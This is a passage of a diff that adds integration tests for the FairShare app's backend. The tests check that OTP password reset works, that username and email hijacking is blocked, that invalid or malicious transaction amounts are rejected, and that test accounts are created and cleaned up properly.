+      expect(confirmReset.body.inCoolDown).toBe(true);
+      expect(confirmReset.body.coolDownHours).toBe(24);
+
+      // Login with old password rejected
+      const oldLogin = await request(server)
+        .post('/api/auth/login')
+        .send({ identifier: newEmail, password: regUser.password });
+      expect(oldLogin.status).toBe(401);
+
+      // Login with new password succeeds
+      const newLogin = await request(server)
+        .post('/api/auth/login')
+        .send({ identifier: newEmail, password: newPass });
+      expect(newLogin.status).toBe(200);
+      expect(newLogin.body.success).toBe(true);
+    });
+
+    it('enforces forgot-password email isolation on sub-account from accounts list: rejects old replaced email with 404, accepts new verified email with 200', async () => {
+      const subId = `acc_sub_iso_${timestamp}`;
+      const oldSubEmail = `sub_old_${timestamp}@fairshare-test.org`;
+      const subUsername = `sub_iso_${timestamp}`;
+      const initialPass = 'SubInitP@ssw0rd!123';
+
+      // 1. Create and sync sub-account in _accounts_list
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_sub_iso`,
+          accounts: [
+            {
+              id: subId,
+              name: 'Sub Isolation Tester',
+              username: subUsername,
+              email: oldSubEmail,
+              passwordHash: initialPass,
+              mode: 'ONLINE',
+              emailVerified: true,
+            },
+          ],
+        });
+
+      // 2. Change sub-account email to new email
+      await request(server).post('/api/test/reset');
+      const newSubEmail = `sub_new_${timestamp}@fairshare-test.org`;
+      const chgOtpRes = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({ userId: subId, currentEmail: oldSubEmail, newEmail: newSubEmail, isUnverified: false });
+      const chgCode = await fetchTestOtp(oldSubEmail, chgOtpRes.body?.code) || await fetchTestOtp(newSubEmail);
+      const verifyChg = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: subId, otp: chgCode, currentEmail: oldSubEmail, newEmail: newSubEmail, username: subUsername });
+      expect(verifyChg.body.success).toBe(true);
+
+      // Verify the new sub-account email
+      await request(server).post('/api/test/reset');
+      const verNewOtp = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: newSubEmail, userId: subId, username: subUsername });
+      const verNewCode = await fetchTestOtp(newSubEmail, verNewOtp.body?.code);
+      await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: newSubEmail, userId: subId, otp: verNewCode });
+
+      // 3. Forgot-password with OLD sub-account email -> MUST RETURN 404
+      await request(server).post('/api/test/reset');
+      const oldResetAttempt = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: oldSubEmail });
+      expect(oldResetAttempt.status).toBe(404);
+      expect(oldResetAttempt.body.success).toBe(false);
+
+      // 4. Forgot-password with NEW verified sub-account email -> MUST RETURN 200
+      const newResetAttempt = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ email: newSubEmail });
+      expect(newResetAttempt.status).toBe(200);
+      expect(newResetAttempt.body.success).toBe(true);
+      const resetOtp = await fetchTestOtp(newSubEmail, newResetAttempt.body?.code);
+      expect(resetOtp).toBeTruthy();
+
+      // 5. Complete password reset for sub-account
+      const newSubPass = 'SubBrandNewP@ss!999';
+      const confirmReset = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({
+          email: newSubEmail,
+          userId: subId,
+          otp: resetOtp,
+          newPassword: newSubPass,
+          confirmPassword: newSubPass,
+        });
+      expect(confirmReset.body.success).toBe(true);
+      expect(confirmReset.body.inCoolDown).toBe(true);
+      expect(confirmReset.body.coolDownHours).toBe(24);
+
+      // Login with old password rejected
+      const oldLogin = await request(server)
+        .post('/api/auth/login')
+        .send({ identifier: newSubEmail, password: initialPass });
+      expect(oldLogin.status).toBe(401);
+
+      // Login with new password succeeds
+      const newLogin = await request(server)
+        .post('/api/auth/login')
+        .send({ identifier: newSubEmail, password: newSubPass });
+      expect(newLogin.status).toBe(200);
+      expect(newLogin.body.success).toBe(true);
+    });
+  });
+
+  // =========================================================================
+  // 6. حماية تمايز الحسابات (AccountList vs Normal Registration)
+  // =========================================================================
+  describe('6. AccountList vs Registration Mutual Isolation', () => {
+    it('prevents normal registration from hijacking a username created in AccountList', async () => {
+      const subUser = `sub_exclusive_${timestamp}`;
+      const subEmail = `sub_exclusive_${timestamp}@example.com`;
+
+      // 1. Created as sub-account in AccountList
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_x`,
+          accounts: [
+            {
+              id: `sub_acc_id_${timestamp}`,
+              name: 'Sub Exclusive',
+              username: subUser,
+              email: subEmail,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+
+      // 2. Someone tries to register a new main account with the same username
+      const hijackAttempt = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: subUser,
+          email: `different_email_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Hijacker',
+        });
+
+      expect([409, 400]).toContain(hijackAttempt.status);
+      expect(hijackAttempt.body.success).toBe(false);
+    });
+
+    it('prevents normal registration from hijacking an email created in AccountList', async () => {
+      const subUser = `sub_email_iso_${timestamp}`;
+      const subEmail = `sub_email_iso_${timestamp}@example.com`;
+
+      await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_em`,
+          accounts: [
+            {
+              id: `sub_acc_em_${timestamp}`,
+              name: 'Sub Email Iso',
+              username: subUser,
+              email: subEmail,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+
+      // Attempt to register with the same email
+      const hijackAttempt = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `diff_user_${timestamp}`,
+          email: subEmail,
+          password: 'Password123!',
+          name: 'Hijacker Two',
+        });
+
+      expect([409, 400]).toContain(hijackAttempt.status);
+      expect(hijackAttempt.body.success).toBe(false);
+    });
+
+    it('prevents normal registration from hijacking a username created in AccountList even without an email', async () => {
+      const noEmailSubUser = `no_email_sub_${timestamp}`;
+
+      // 1. Sub-account created in AccountList with ONLY username (no email)
+      const syncRes = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_${timestamp}_no_em`,
+          accounts: [
+            {
+              id: `sub_acc_no_em_${timestamp}`,
+              name: 'No Email Account',
+              username: noEmailSubUser,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(syncRes.status).toBe(200);
+
+      // 2. /api/auth/check-availability reports username is taken
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({ username: noEmailSubUser });
+      expect(checkRes.status).toBe(200);
+      expect(checkRes.body.usernameTaken).toBe(true);
+
+      // 3. Normal registration cannot take this username
+      const hijackRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: noEmailSubUser,
+          email: `brand_new_email_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Hijacker Three',
+        });
+      expect([409, 400]).toContain(hijackRes.status);
+      expect(hijackRes.body.success).toBe(false);
+    });
+
+    it('prevents AccountList from stealing a username already taken by an existing registered user', async () => {
+      // testUserA already registered
+      const syncAttempt = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_other_${timestamp}`,
+          accounts: [
+            {
+              id: `sub_acc_dup_${timestamp}`,
+              name: 'Duplicate Username Imposter',
+              username: testUserA.username,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+
+      expect(syncAttempt.status).toBe(200);
+
+      // Verify that the imposter was NOT granted access or ownership
+      const checkAvail = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: testUserA.username,
+          userId: `owner_other_${timestamp}`,
+        });
+      expect(checkAvail.body.usernameTaken).toBe(true);
+    });
+
+    it('prevents AccountList from stealing a username already taken by another sub-account in a different AccountList', async () => {
+      const uniqueSubUser = `shared_sub_target_${timestamp}`;
+
+      // 1. First user registers this sub-account
+      const firstSync = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_first_${timestamp}`,
+          accounts: [
+            {
+              id: `sub_1_${timestamp}`,
+              name: 'First Sub Account',
+              username: uniqueSubUser,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(firstSync.status).toBe(200);
+
+      // 2. Second different user attempts to create a sub-account with identical username
+      const secondSync = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: `owner_second_${timestamp}`,
+          accounts: [
+            {
+              id: `sub_2_${timestamp}`,
+              name: 'Second Sub Account',
+              username: uniqueSubUser,
+              mode: 'OFFLINE',
+            },
+          ],
+        });
+      expect(secondSync.status).toBe(200);
+
+      // 3. Normal registration cannot take this sub-account username
+      const hijackAttempt = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uniqueSubUser,
+          email: `hijack_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Hijacker Four',
+        });
+      expect([409, 400]).toContain(hijackAttempt.status);
+      expect(hijackAttempt.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 7. سلامة المعاملات المالية وقبول المبالغ الصفرية والسالبة ومنع NaN والتلاعب
+  // =========================================================================
+  describe('7. Transaction Integrity & Amount Exploit Prevention', () => {
+    it('strictly rejects create-online transaction with zero amount (Zero Amount Exploit Rejection)', async () => {
+      const res = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: `tx_zero_${timestamp}`,
+            originalAmount: 0,
+            signedAmount: 0,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      expect(res.status).toBe(400);
+      expect(res.body.success).toBe(false);
+      expect(res.body.zeroAmountBlocked).toBe(true);
+    });
+
+    it('strictly rejects create-online transaction with self (Self-Lending Shield)', async () => {
+      const resSelf = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserA.username,
+          transaction: {
+            id: `tx_self_${timestamp}`,
+            originalAmount: 100,
+            signedAmount: 100,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      expect(resSelf.status).toBe(400);
+      expect(resSelf.body.success).toBe(false);
+      expect(resSelf.body.selfLendingBlocked).toBe(true);
+    });
+
+    it('rejects create-online transaction with negative amount (Inversion Attack Prevention)', async () => {
+      const resNeg = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: `tx_neg_${timestamp}`,
+            originalAmount: -50,
+            signedAmount: -50,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      expect(resNeg.status).toBe(400);
+      expect(resNeg.body.success).toBe(false);
+      expect(resNeg.body.inversionAttackDetected).toBe(true);
+    });
+
+    it('rejects create-online transaction with NaN or invalid string', async () => {
+      const resNaN = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: `tx_nan_${timestamp}`,
+            originalAmount: 'abc' as any,
+            signedAmount: 'abc' as any,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      expect(resNaN.status).toBe(400);
+      expect(resNaN.body.success).toBe(false);
+    });
+
+    it('rejects create-online transaction with Infinity or non-finite numbers', async () => {
+      const resInf = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: `tx_inf_${timestamp}`,
+            originalAmount: Infinity as any,
+            signedAmount: Infinity as any,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      expect(resInf.status).toBe(400);
+      expect(resInf.body.success).toBe(false);
+    });
+
+    it('rejects create-online transaction when required username parameters are missing', async () => {
+      const resMissing = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          transaction: {
+            id: `tx_miss_${timestamp}`,
+            originalAmount: 50,
+            signedAmount: 50,
+            originalCurrency: 'USD',
+          },
+        });
+
+      expect(resMissing.status).toBe(400);
+      expect(resMissing.body.success).toBe(false);
+    });
+
+    it('accepts valid positive transaction and creates mirrored transaction for counterparty', async () => {
+      const txId = `tx_valid_${timestamp}`;
+      const res = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: txId,
+            originalAmount: 75,
+            signedAmount: 75,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+            note: 'Lunch bill',
+          },
+        });
+
+      expect(res.status).toBe(200);
+      expect(res.body.success).toBe(true);
+    });
+
+    it('sanitizes sync-ledgers payload to accept zero/negative and discard NaN transactions without crashing', async () => {
+      const syncRes = await request(server)
+        .post('/api/sync-ledgers')
+        .send({
+          userId: testUserA.id,
+          mode: 'OFFLINE',
+          transactions: [
+            { id: `tx_good_${timestamp}`, originalAmount: 50, signedAmount: 50 },
+            { id: `tx_zero_${timestamp}`, originalAmount: 0, signedAmount: 0 },
+            { id: `tx_neg_${timestamp}`, originalAmount: -25, signedAmount: -25 },
+            { id: `tx_bad_nan_${timestamp}`, originalAmount: 'bad_val', signedAmount: 'bad_val' },
+          ],
+        });
+
+      expect(syncRes.status).toBe(200);
+      expect(syncRes.body.success).toBe(true);
+
+      // Verify stored transactions include the 3 valid numeric ones and discards the NaN
+      const pullRes = await request(server)
+        .post('/api/pull-ledgers')
+        .send({ userId: testUserA.id });
+
+      expect(pullRes.status).toBe(200);
+      const returnedTransactions = pullRes.body.transactions || pullRes.body.ledgers?.[`${testUserA.id}_${testUserA.id}_OFFLINE`]?.transactions || [];
+      expect(returnedTransactions.length).toBe(3);
+      expect(returnedTransactions.map((t: any) => t.id)).toContain(`tx_good_${timestamp}`);
+      expect(returnedTransactions.map((t: any) => t.id)).toContain(`tx_zero_${timestamp}`);
+      expect(returnedTransactions.map((t: any) => t.id)).toContain(`tx_neg_${timestamp}`);
+    });
+
+    it('prevents modifying or cancelling an already confirmed (immutable) transaction', async () => {
+      const txId = `tx_imm_${timestamp}`;
+
+      // 1. Create online transaction
+      await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: txId,
+            originalAmount: 120,
+            signedAmount: 120,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+          },
+        });
+
+      // 2. Confirm the transaction
+      const confirmRes = await request(server)
+        .post('/api/transactions/respond-online')
+        .send({
+          responderUsername: testUserB.username,
+          senderUsername: testUserA.username,
+          actionType: 'CONFIRM',
+          transactionId: txId,
+          amount: 120,
+          currency: 'USD',
+        });
+      expect(confirmRes.status).toBe(200);
+      expect(confirmRes.body.finalStatus).toBe('CONFIRMED');
+
+      // 3. Attempt to reject or cancel the confirmed transaction by the Debtor (testUserB)
+      const debtorCancelAttempt = await request(server)
+        .post('/api/transactions/respond-online')
+        .send({
+          responderUsername: testUserB.username,
+          senderUsername: testUserA.username,
+          actionType: 'REJECT',
+          transactionId: txId,
+          amount: 120,
+          currency: 'USD',
+          reason: 'Debtor malicious cancellation attempt',
+        });
+
+      expect([403, 400]).toContain(debtorCancelAttempt.status);
+      expect(debtorCancelAttempt.body.success).toBe(false);
+      expect(debtorCancelAttempt.body.error).toMatch(/موثقة|غير قابلة|تعديل/i);
+
+      // 4. Attempt to reject or cancel the confirmed transaction by the Creditor (testUserA)
+      const creditorCancelAttempt = await request(server)
+        .post('/api/transactions/respond-online')
+        .send({
+          responderUsername: testUserA.username,
+          senderUsername: testUserB.username,
+          actionType: 'REJECT',
+          transactionId: txId,
+          amount: 120,
+          currency: 'USD',
+          reason: 'Creditor unilateral modification attempt',
+        });
+
+      expect([403, 400]).toContain(creditorCancelAttempt.status);
+      expect(creditorCancelAttempt.body.success).toBe(false);
+      expect(creditorCancelAttempt.body.error).toMatch(/موثقة|غير قابلة|تعديل/i);
+    });
+
+    it('allows counterparty to legitimately reject a pending transaction with reason and updates finalStatus to REJECTED', async () => {
+      const txRejectId = `tx_to_reject_${timestamp}`;
+      // 1. Create a pending transaction
+      const createRes = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: txRejectId,
+            originalAmount: 99,
+            signedAmount: 99,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+            note: 'Pending transaction to reject',
+          },
+        });
+      expect(createRes.status).toBe(200);
+
+      // 2. Counterparty legitimately rejects the pending transaction
+      const rejectRes = await request(server)
+        .post('/api/transactions/respond-online')
+        .send({
+          responderUsername: testUserB.username,
+          senderUsername: testUserA.username,
+          actionType: 'REJECT',
+          transactionId: txRejectId,
+          amount: 99,
+          currency: 'USD',
+          reason: 'المبلغ غير دقيق وتم الاتفاق على رقم آخر',
+        });
+
+      expect(rejectRes.status).toBe(200);
+      expect(rejectRes.body.finalStatus).toBe('REJECTED');
+      expect(rejectRes.body.success).toBe(true);
+    });
+  });
+
+  // =========================================================================
+  // 8. 100% Real ONLINE Mode Lifecycle & Operations
+  // =========================================================================
+  describe('8. Real ONLINE Mode Lifecycle & Operations', () => {
+    it('verifies that accounts in ONLINE mode have emailVerified=true and valid online auth sessions', async () => {
+      const loginResA = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.email,
+          password: testUserA.password,
+        });
+
+      expect(loginResA.status).toBe(200);
+      expect(loginResA.body.success).toBe(true);
+      expect(loginResA.body.token).toBeDefined();
+      expect(loginResA.body.user.emailVerified).toBe(true);
+
+      const loginResB = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserB.username,
+          password: testUserB.password,
+        });
+
+      expect(loginResB.status).toBe(200);
+      expect(loginResB.body.success).toBe(true);
+      expect(loginResB.body.token).toBeDefined();
+      expect(loginResB.body.user.emailVerified).toBe(true);
+    });
+
+    it('finds verified online users in real-time online user search (/api/users/search)', async () => {
+      const searchRes = await request(server)
+        .get(`/api/users/search?q=${encodeURIComponent(testUserB.username)}`);
+
+      expect(searchRes.status).toBe(200);
+      expect(searchRes.body.success).toBe(true);
+      expect(Array.isArray(searchRes.body.users)).toBe(true);
+      const found = searchRes.body.users.find(
+        (u: any) => u.username.toLowerCase() === testUserB.username.toLowerCase()
+      );
+      expect(found).toBeDefined();
+      expect(found.username).toBe(testUserB.username);
+    });
+
+    it('creates a real online transaction with mode=ONLINE and status=PENDING_APPROVAL', async () => {
+      const onlineTxId = `tx_real_online_${timestamp}`;
+      const createRes = await request(server)
+        .post('/api/transactions/create-online')
+        .send({
+          senderUserId: testUserA.id,
+          senderUsername: testUserA.username,
+          senderName: testUserA.name,
+          targetUsername: testUserB.username,
+          transaction: {
+            id: onlineTxId,
+            originalAmount: 250,
+            signedAmount: 250,
+            originalCurrency: 'USD',
+            type: 'GIVE',
+            mode: 'ONLINE',
+            status: 'PENDING_APPROVAL',
+            description: 'Real Online Shared Dinner',
+            date: new Date().toISOString(),
+          },
+        });
+
+      expect(createRes.status).toBe(200);
+      expect(createRes.body.success).toBe(true);
+      expect(createRes.body.transaction).toBeDefined();
+      expect(createRes.body.targetNotificationCreated).toBe(true);
+    });
+
+    it('counterparty responds and confirms the online transaction to CONFIRMED', async () => {
+      const onlineTxId = `tx_real_online_${timestamp}`;
+      const respondRes = await request(server)
+        .post('/api/transactions/respond-online')
+        .send({
+          responderUsername: testUserB.username,
+          senderUsername: testUserA.username,
+          actionType: 'CONFIRM',
+          transactionId: onlineTxId,
+          amount: 250,
+          currency: 'USD',
+        });
+
+      expect(respondRes.status).toBe(200);
+      expect(respondRes.body.success).toBe(true);
+      expect(respondRes.body.finalStatus).toBe('CONFIRMED');
+    });
+
+    it('synchronizes and persists full online ledger data (/api/sync-ledgers)', async () => {
+      const syncRes = await request(server)
+        .post('/api/sync-ledgers')
+        .send({
+          userId: testUserA.id,
+          accountId: 'acc_current',
+          mode: 'ONLINE',
+          walletCash: 500,
+          currency: 'USD',
+          walletCurrency: 'USD',
+          secondaryCurrency: 'LBP',
+          contacts: [
+            {
+              id: `cnt_${testUserB.username}`,
+              name: testUserB.name,
+              serverUsername: testUserB.username,
+              phone: '',
+              isServerRegistered: true,
+            },
+          ],
+          transactions: [
+            {
+              id: `tx_real_online_${timestamp}`,
+              contactName: testUserB.name,
+              contactServerUsername: testUserB.username,
+              originalAmount: 250,
+              signedAmount: 250,
+              originalCurrency: 'USD',
+              mode: 'ONLINE',
+              status: 'CONFIRMED',
+              date: new Date().toISOString(),
+            },
+          ],
+        });
+
+      expect(syncRes.status).toBe(200);
+      expect(syncRes.body.success).toBe(true);
+
+      // Verify pulling the online ledger back
+      const pullRes = await request(server)
+        .get(`/api/sync/pull?userId=${testUserA.id}&accountId=acc_current&mode=ONLINE`);
+
+      expect(pullRes.status).toBe(200);
+      expect(pullRes.body.success).toBe(true);
+      expect(pullRes.body.walletCash).toBe(500);
+      expect(pullRes.body.transactions.length).toBeGreaterThanOrEqual(1);
+    });
+  });
+
+  // =========================================================================
+  // 9. OTP Test Inspection, Server & Cloudflare Test Account Lifecycle & Full Cleanup
+  // =========================================================================
+  describe('9. OTP Test Inspection, Cloudflare & Server Test Account Lifecycle & Complete Cleanup', () => {
+    const tempTestUser = {
+      username: `fb_cleanup_${timestamp}`,
+      email: `fb_cleanup_${timestamp}@example.com`,
+      password: 'Password123!',
+      name: 'Cloudflare Cleanup User',
+    };
+    let tempUserId = '';
+
+    it('creates an online test account and verifies OTP retrieval via /api/test/get-otp without external mail client', async () => {
+      // 1. Register test account
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send(tempTestUser);
+
+      expect(regRes.status).toBe(201);
+      expect(regRes.body.success).toBe(true);
+      tempUserId = regRes.body.user.id;
+      expect(tempUserId).toBeDefined();
+
+      // 2. Dispatch verification OTP
+      await request(server).post('/api/test/reset');
+      const otpSendRes = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: tempTestUser.email, userId: tempUserId });
+
+      expect(otpSendRes.body.success).toBe(true);
+
+      // 3. Inspect active OTP via test inspection endpoint
+      const getOtpRes = await request(server)
+        .get(`/api/test/get-otp?email=${encodeURIComponent(tempTestUser.email)}`);
+
+      expect(getOtpRes.status).toBe(200);
+      expect(getOtpRes.body.success).toBe(true);
+      expect(getOtpRes.body.otp).toMatch(/^\d{6}$/);
+
+      // 4. Complete verification using the retrieved OTP
+      const confirmRes = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({
+          email: tempTestUser.email,
+          userId: tempUserId,
+          otp: getOtpRes.body.otp,
+        });
+
+      expect(confirmRes.status).toBe(200);
+      expect(confirmRes.body.success).toBe(true);
+      expect(confirmRes.body.user?.emailVerified).toBe(true);
+    });
+
+    it('confirms the test account is active and marked taken across server availability checks', async () => {
+      const checkRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: tempTestUser.username,
+          email: tempTestUser.email,
+        });
+
+      expect(checkRes.status).toBe(200);
+      expect(checkRes.body.usernameTaken).toBe(true);
+      expect(checkRes.body.emailTaken).toBe(true);
+    });
+
+    it('permanently deletes the test account from server and Cloudflare (/api/test/delete-user)', async () => {
+      const deleteRes = await request(server)
+        .post('/api/test/delete-user')
+        .send({
+          userId: tempUserId,
+          email: tempTestUser.email,
+          username: tempTestUser.username,
+        });
+
+      expect(deleteRes.status).toBe(200);
+      expect(deleteRes.body.success).toBe(true);
+      expect(deleteRes.body.message).toMatch(/deleted/i);
+    });
+
+    it('confirms the test account is completely gone and its username/email are 100% available again', async () => {
+      const postDeleteCheck = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          username: tempTestUser.username,
+          email: tempTestUser.email,
+        });
+
+      expect(postDeleteCheck.status).toBe(200);
+      expect(postDeleteCheck.body.usernameTaken).toBe(false);
+      expect(postDeleteCheck.body.emailTaken).toBe(false);
+
+      // Login attempt must fail with 401/404
+      const loginAttempt = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: tempTestUser.email,
+          password: tempTestUser.password,
+        });
+
+      expect([401, 404]).toContain(loginAttempt.status);
+      expect(loginAttempt.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 10. دورة حياة التحقق من الحساب (قبل وبعد تغيير الإيميل، موثق وغير موثق، حساب جديد أو قائمة حسابات)
+  // =========================================================================
+  describe('10. Verification Lifecycle: Before/After Email Change, Verified/Unverified, New vs Accounts List', () => {
+    const cycleTs = Date.now();
+    const cycleUser = {
+      username: `cycle_${cycleTs}`,
+      email: `my.personal.gmail.${cycleTs}@gmail.com`,
+      password: 'SafeCyclePass999!',
+      name: 'Cycle Owner User',
+      id: '',
+    };
+    const cycleSubAcct = {
+      id: `acc_cycle_sub_${cycleTs}`,
+      username: `cyclesub_${cycleTs}`,
+      email: `cycle.sub.gmail.${cycleTs}@gmail.com`,
+      name: 'Cycle Sub Account',
+    };
+    const newTargetEmail = `cycle_new_email_${cycleTs}@example.com`;
+
+    it('creates new account in unverified state and recognizes own email as available without false conflict', async () => {
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send(cycleUser);
+
+      expect([200, 201]).toContain(regRes.status);
+      expect(regRes.body.success).toBe(true);
+      cycleUser.id = regRes.body.user?.id;
+      expect(cycleUser.id).toBeTruthy();
+      expect(regRes.body.user?.emailVerified).toBe(false);
+
+      // Check availability with owner credentials: MUST NOT claim email is taken!
+      const availRes = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: cycleUser.email,
+          userId: cycleUser.id,
+          username: cycleUser.username,
+          excludeUserId: cycleUser.id,
+          excludeEmail: cycleUser.email,
+          excludeUsername: cycleUser.username,
+          currentEmail: cycleUser.email,
+        });
+
+      expect(availRes.status).toBe(200);
+      expect(availRes.body.emailTaken).toBe(false);
+    });
+
+    it('verifies the new account BEFORE changing email via OTP flow', async () => {
+      await request(server).post('/api/test/reset');
+
+      const sendRes = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: cycleUser.email,
+          userId: cycleUser.id,
+          username: cycleUser.username,
+        });
+
+      expect(sendRes.status).toBe(200);
+      const otp = await fetchTestOtp(cycleUser.email, sendRes.body?.code);
+      expect(otp).toBeTruthy();
+
+      const confRes = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({
+          email: cycleUser.email,
+          userId: cycleUser.id,
+          otp,
+        });
+
+      expect(confRes.status).toBe(200);
+      expect(confRes.body.success).toBe(true);
+      expect(confRes.body.user?.emailVerified).toBe(true);
+    });
+
+    it('changes email of the verified account and verifies the account AFTER email change', async () => {
+      await request(server).post('/api/test/reset');
+
+      const sendChg = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: cycleUser.id,
+          currentEmail: cycleUser.email,
+          newEmail: newTargetEmail,
+          username: cycleUser.username,
+          isUnverified: false,
+        });
+
+      expect(sendChg.status).toBe(200);
+      let chgOtp = sendChg.body?.code;
+      if (!chgOtp) {
+        chgOtp = await fetchTestOtp(cycleUser.email);
+        if (!chgOtp) chgOtp = await fetchTestOtp(newTargetEmail);
+      }
+      expect(chgOtp).toBeTruthy();
+
+      const confChg = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: cycleUser.id,
+          otp: chgOtp,
+          currentEmail: cycleUser.email,
+          newEmail: newTargetEmail,
+          username: cycleUser.username,
+        });
+
+      expect(confChg.status).toBe(200);
+      expect(confChg.body.success).toBe(true);
+      expect(confChg.body.user?.email).toBe(newTargetEmail);
+
+      // Verify account after email change
+      await request(server).post('/api/test/reset');
+      const sendVerAfter = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: newTargetEmail,
+          userId: cycleUser.id,
+          username: cycleUser.username,
+        });
+
+      expect(sendVerAfter.status).toBe(200);
+      const afterOtp = await fetchTestOtp(newTargetEmail, sendVerAfter.body?.code);
+      expect(afterOtp).toBeTruthy();
+
+      const confAfter = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({
+          email: newTargetEmail,
+          userId: cycleUser.id,
+          otp: afterOtp,
+        });
+
+      expect(confAfter.status).toBe(200);
+      expect(confAfter.body.success).toBe(true);
+      expect(confAfter.body.user?.emailVerified).toBe(true);
+    });
+
+    it('allows restoring or changing back to user original Gmail without false collision ("وهو أصلاً لي")', async () => {
+      await request(server).post('/api/test/reset');
+
+      const restoreAvail = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: cycleUser.email,
+          userId: cycleUser.id,
+          username: cycleUser.username,
+          excludeEmail: newTargetEmail,
+          currentEmail: newTargetEmail,
+        });
+
+      expect(restoreAvail.status).toBe(200);
+      expect(restoreAvail.body.emailTaken).toBe(false);
+    });
+
+    it('creates account in Accounts List (_accounts_list) and completes verification lifecycle', async () => {
+      await request(server).post('/api/test/reset');
+
+      // Sync sub-account into Accounts List
+      const syncRes = await request(server)
+        .post('/api/sync-ledgers')
+        .send({
+          userId: cycleUser.id,
+          accountId: 'accounts_list',
+          mode: 'ONLINE',
+          transactions: [
+            {
+              id: cycleSubAcct.id,
+              name: cycleSubAcct.name,
+              username: cycleSubAcct.username,
+              email: cycleSubAcct.email,
+              emailVerified: false,
+              mode: 'OFFLINE',
+            },
+          ],
+          contacts: [],
+          walletCash: 0,
+        });
+
+      expect([200, 201]).toContain(syncRes.status);
+
+      // Availability check for Accounts List sub-account must NOT be taken for its owner
+      const subAvail = await request(server)
+        .post('/api/auth/check-availability')
+        .send({
+          email: cycleSubAcct.email,
+          userId: cycleSubAcct.id,
+          username: cycleSubAcct.username,
